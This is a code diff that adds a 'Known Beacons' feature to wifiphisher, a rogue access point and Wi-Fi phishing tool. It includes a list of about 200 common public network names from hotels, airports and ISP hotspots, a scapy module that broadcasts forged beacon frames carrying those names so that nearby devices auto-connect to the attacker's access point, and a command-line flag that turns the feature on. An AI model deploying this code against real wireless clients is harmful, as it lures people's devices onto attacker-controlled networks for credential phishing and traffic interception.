@@ -1,0 +1,455 @@
+diff --git a/wifiphisher/common/constants.py b/wifiphisher/common/constants.py
+index fafb3e7e..afd265e3 100644
+--- a/wifiphisher/common/constants.py
++++ b/wifiphisher/common/constants.py
+@@ -13,6 +13,7 @@
+ DEAUTH_EXTENSION = "deauth"
+ LURE10_EXTENSION = "lure10"
+ WPSPBC = "wpspbc"
++KNOWN_BEACONS_EXTENSION = "knownbeacons"
+ HANDSHAKE_VALIDATE_EXTENSION = "handshakeverify"
+ DEFAULT_EXTENSIONS = [DEAUTH_EXTENSION]
+ EXTENSIONS_LOADPATH = "wifiphisher.extensions."
+@@ -28,6 +29,7 @@
+ LOGOS_DIR = dir_of_data + "logos/"
+ LOCS_DIR = dir_of_data + "locs/"
+ MAC_PREFIX_FILE = dir_of_data + "wifiphisher-mac-prefixes"
++KNOWN_WLANS_FILE = dir_of_data + "wifiphisher-known-open-wlans"
+ POST_VALUE_PREFIX = "wfphshr"
+ NETWORK_IP = "10.0.0.0"
+ NETWORK_MASK = "255.255.255.0"
+@@ -151,5 +153,10 @@
+ # Fourway handshake extension
+ CONST_A = "Pairwise key expansion"
+ 
+-# RogueAp related
++# Rogue AP related
+ DENY_MACS_PATH = '/tmp/hostapd.deny'
++
++# Known Beacons
++KB_INTERVAL = 20
++KB_BUCKET_SIZE = 60
++KB_BEACON_CAP = 0x2105 
+diff --git a/wifiphisher/data/wifiphisher-known-open-wlans b/wifiphisher/data/wifiphisher-known-open-wlans
+new file mode 100644
+index 00000000..30c0eadd
+--- /dev/null
++++ b/wifiphisher/data/wifiphisher-known-open-wlans
+@@ -0,0 +1,212 @@
++! Common WiFi ESSIDs
++Guest
++guest
++FreeWifi
++AndroidAP
++public
++airport
++guestnet
++test
++Home
++wireless
++WLAN
++internet
++Free Public WiFi
++wifi
++freephonie
++walmartwifi
++Hy-Vee Public WiFi
++backup
++GuestWiFi
++GuestWireless
++default
++Vodafone Hotspot
++Vodafone Homespot
++Free Internet Access
++iPhone
++setup
++portthru
++no_ssid
++Motorola
++xerox
++0
++cafe
++Hotel
++Android
++conference
++House
++router
++freebox
++homewifi
++net
++Maria
++martin
++alpha
++My Network
++Sainsbury's WiFi
++OnAir
++
++! Hotels
++Radisson_Guest
++Marriott_Guest
++hhonors
++hhonors_public
++Hilton Honors
++holidayinn
++Aloft-Guestrooms
++Park-Inn-Guest
++
++! Airports
++Airport_Free_WiFi
++Frankfurt Airport
++_Heathrow Wi-Fi
++sjcfreewifi
++#SFO FREE WIFI
++TKLounge
++AIRPORT_GUEST
++ATL Free Wi-Fi
++MEM Free WiFi
++#sanfreewifi
++Kubi
++Sofia Airport Public
++Emperor_Hotspot
++Airport_Free_Wifi_AENA
++T-Com Hotspot
++_stanstedairport
++mycloud
++ZurichAirport
++Free_EuroAirport_WiFi
++WIFI_BEN_GURION_AIRPORT
++CIAL_Free_WiFi
++wifi-airport
++SXM AIRPORT FREE WIFI
++AA2000-Personal
++BT Openzone
++Dublin Airport Free WiFi
++Free Airport WiFi Telekom
++Tbilisi Loves You
++#AirportPVG-WIFI
++Kubi
++ENTEL-SCZ
++TIBAHAIRPORTS
++AirportWiFi
++Civil_Aviation7
++WIFI_Aeroport_MedV
++Free Wifi - Munich Aiport
++bologna airport free wifi
++AlwaysOn
++Invest Lithuania FREE WIFI VNO
++VIP_INTTL
++NoiBai AirPort FreeWifi
++_VINCI Airports
++Baku Airport Free
++Luton Airport WIFI
++@GDNAirport_hotspot
++Airport Free Wi-Fi
++TSN_Wifi_Express
++Free Boryspil WiFi
++HAM AIRPORT FREE WIFI
++AEROPUERTO WIFI
++Airport Public Wifi
++Airport_Free_WiFi_AENA
++Freewave
++Halifax_Airport
++Free Wi-Fi for you by Finavia
++Digital El Paso
++TUS-hotspot
++30min free wifi Vodafone
++FreeAirportWiFi
++#WiFi@Changi
++HANEDA-FREE-WIFI
++FreeWiFi-NARITA
++Maltairport Wi-Fi
++KPN
++NFWIFI
++_EDI FREE WIFI
++Adelaide Airport Free Wifi
++Odessa Airport
++JMAA WIFI
++AIRPORT FREE-WIFI
++Airport Free
++TSAIA_PUBLIC
++Gatwick FREE Wi-Fi
++#HKAirport Free WiFi
++Free YYC
++YQB-Internet
++PSP Airport
++Wi-Fi WIN CLUB
++Wateen-Free-Wi-Fi
++WIFI_PUBLIC_AEROPORT
++flyboise
++AirNZ_Lounge
++Airport_free_WIFI_AENA
++FREEinternetBLL
++Fred-e-zone
++KPN hotspot
++FREE_wifi@Langkawi
++EIA_FREE_WIFI
++
++! Router-specific
++linksys
++NETGEAR
++dlink
++asus
++Tp-link
++belkin54g
++netgear-guest
++cisco
++
++! Fon Type ESSIDs
++attwifi
++xfinitywifi
++BTWiFi-with-FON
++BTWifi-X
++BTWiFi
++UPC Wi-Free
++Ziggo
++optimumwifi
++eduroam
++FreeWifi_secure
++XFINITY
++cablewifi
++KPN Fon
++OTE WiFi Fon
++BTWIFI
++Telekom_FON
++Telekom
++TELENETHOMESPOT
++SFR WiFi Mobile
++TelenetWiFree
++SFR WiFi FON
++TWCWiFi
++UPC WifiSpots
++BTFON
++PROXIMUS_AUTO_FON
++PROXIMUS_FON
++Fon WiFi
++FRITZ!Box Fon WLAN 7360
++FRITZ!Box Fon WLAN 7390
++FRITZ!Box Fon WLAN 7170
++FRITZ!Box Fon WLAN 7270
++FRITZ!Box Fon WLAN 7050
++FRITZ!Box 7362 SL
++FRITZ!Box 7312
++FRITZ!Box 6490 Cable
++FON_ZON_FREE_INTERNET
++FON_BELGACOM
++FON_FREE_INTERNET
++NOS_WIFI_Fon
++FON_FREE_EAP
++Oi WiFi Fon
++Fon
++Telekom Fon
++FON_FREE_ssid
++FON_MTS
++orange
++orange12
++BTOpenzone
++Virgin media
++Unitymedia WifiSpot
++Telstra AIR
++0001softbank
++EAGLE
+diff --git a/wifiphisher/extensions/knownbeacons.py b/wifiphisher/extensions/knownbeacons.py
+new file mode 100644
+index 00000000..02b7334c
+--- /dev/null
++++ b/wifiphisher/extensions/knownbeacons.py
+@@ -0,0 +1,152 @@
++"""
++Extension that sends a number of known beacons to trigger the AUTO-CONNECT flag.
++"""
++
++import logging
++import time
++from collections import defaultdict
++import wifiphisher.common.constants as constants
++import scapy.layers.dot11 as dot11
++
++logger = logging.getLogger(__name__)
++
++class Knownbeacons(object):
++    """
++    Sends a number of known beacons to trigger the Auto-Connect flag.
++    """
++
++    def __init__(self, shared_data):
++        """
++        Setup the class with all the given arguments
++
++        :param self: A Beacons object
++        :param data: Shared data from main engine
++        :type self: Beacons
++        :type data: dict
++        :return: None
++        :rtype: None
++        """
++
++        self.data = shared_data
++        # store channel to frame list
++        self._packets_to_send = defaultdict(list)
++        self._starttime = time.time()
++        self._msg = []
++        self._full_pkt_list = self._get_known_beacons()
++
++
++    def _get_known_beacons(self):
++        """
++        Retrieve the popular ESSIDs from the text file
++        and then construct all the known beacon frames.
++
++        :param self: A Beacons object
++        :type self: Beacons
++        :return: A list with all the beacon frames
++        :rtype: list
++        """
++
++        beacons = list()
++        essid = str()
++        bssid = self.data.rogue_ap_mac
++
++        # locate the known WLANS file
++        area_file = constants.KNOWN_WLANS_FILE
++
++        with open(area_file) as _file:
++            for line in _file:
++                if line.startswith("!"):
++                    continue
++                essid = line.rstrip() 
++
++                # craft the required packet parts
++                frame_part_0 = dot11.RadioTap()
++                frame_part_1 = dot11.Dot11(
++                    subtype=8,
++                    addr1=constants.WIFI_BROADCAST,
++                    addr2=bssid,
++                    addr3=bssid)
++                frame_part_2 = dot11.Dot11Beacon(cap=constants.KB_BEACON_CAP)
++                frame_part_3 = dot11.Dot11Elt(ID="SSID", info=essid)
++                frame_part_4 = dot11.Dot11Elt(
++                    ID="Rates", info=constants.AP_RATES)
++                frame_part_5 = dot11.Dot11Elt(ID="DSset", info=chr(7))
++
++                # create a complete packet by combining the parts
++                complete_frame = (
++                    frame_part_0 / frame_part_1 / frame_part_2 /
++                    frame_part_3 / frame_part_4 / frame_part_5)
++                # add the frame to the list
++                beacons.append(complete_frame)
++        return beacons
++
++    def get_packet(self, pkt):
++        """
++        We start broadcasting the beacons on the first received packet
++
++        :param self: A Knownbeacons object
++        :param packet: A scapy.layers.RadioTap object
++        :type self: Knownbeacons
++        :type packet: scapy.layers.RadioTap
++        :return: A tuple containing ["*"] followed by a list of
++            the crafted beacon frames
++        :rtype: tuple(list, list)
++        .. warning: pkt is not used here but should not be removed since
++            this prototype is requirement
++        """
++
++        # If INTERVAL seconds have passed...
++        if (time.time() - self._starttime > constants.KB_INTERVAL):
++            # Do a list shift
++            self._full_pkt_list = self._full_pkt_list[constants.KB_BUCKET_SIZE:] + \
++                                    self._full_pkt_list[:constants.KB_BUCKET_SIZE]
++            self._starttime = time.time()
++            first_essid = self._full_pkt_list[0][dot11.Dot11Elt].info.decode("utf8")
++            last_essid = self._full_pkt_list[constants.KB_BUCKET_SIZE-1][dot11.Dot11Elt].info.decode("utf8")
++
++            self._msg.append("Sending %s known beacons (%s ... %s)" % \
++                            (str(constants.KB_BUCKET_SIZE), first_essid, \
++                            last_essid))
++
++        self._packets_to_send["*"] = self._full_pkt_list[:constants.KB_BUCKET_SIZE]
++        return self._packets_to_send
++
++    def send_output(self):
++        """
++        Sending Knownbeacons notification
++
++        :param self: A Knownbeacons object
++        :type self: Knownbeacons
++        :return: list of notification messages
++        :rtype: list
++        .. note: Only sends notification for the first time to reduce
++            clutters
++        """
++
++        if self._msg:
++            return self._msg
++        return ["Sending known beacons..."]
++
++    def send_channels(self):
++        """
++        Send all interested channels
++
++        :param self: A Knownbeacons object
++        :type self: Knownbeacons
++        :return: A list with all the channels interested
++        :rtype: list
++        .. note: Only the channel of the target AP is sent here
++        """
++
++        return [self.data.target_ap_channel]
++
++    def on_exit(self):
++        """
++        :param self: A Knownbeacons object
++        :type self: Knownbeacons
++        Free all the resources regarding to this module
++        :return: None
++        :rtype: None
++        """
++
++        pass
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+index e4988c37..b7f17cf9 100644
+--- a/wifiphisher/extensions/lure10.py
++++ b/wifiphisher/extensions/lure10.py
+@@ -25,7 +25,7 @@ def __init__(self, shared_data):
+ 
+         :param self: A Lure10 object
+         :param data: Shared data from main engine
+-        :type self: Deauthentication
++        :type self: Lure10
+         :type data: dict
+         :return: None
+         :rtype: None
+@@ -65,7 +65,7 @@ def get_packet(self, pkt):
+ 
+             with open(area_file) as _file:
+                 for line in _file:
+-                    # remove any white space and store the bssid(fist word)
++                    # remove any white space and store the BSSD (first word)
+                     line.strip()
+                     bssid = line.split(" ", 1)[0]
+ 
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 3988a6c8..95ad9452 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -139,6 +139,11 @@ def parse_args():
+     parser.add_argument("-wAI", "--wpspbc-assoc-interface",
+                         help="The WLAN interface used for associating to the WPS AccessPoint.",
+                         )
++    parser.add_argument(
++        "-kB",
++        "--known-beacons",
++        help="Broadcast a number of beacon frames advertising popular WLANs",
++        action='store_true')
+ 
+     return parser.parse_args()
+ 
+@@ -543,6 +548,8 @@ def start(self):
+                 extensions.remove(DEAUTH_EXTENSION)
+             if args.wpspbc_exploit:
+                 extensions.append(WPSPBC)
++            if args.known_beacons:
++                extensions.append(KNOWN_BEACONS_EXTENSION)
+             self.em.set_extensions(extensions)
+             self.em.init_extensions(shared_data)
+             self.em.start_extensions()
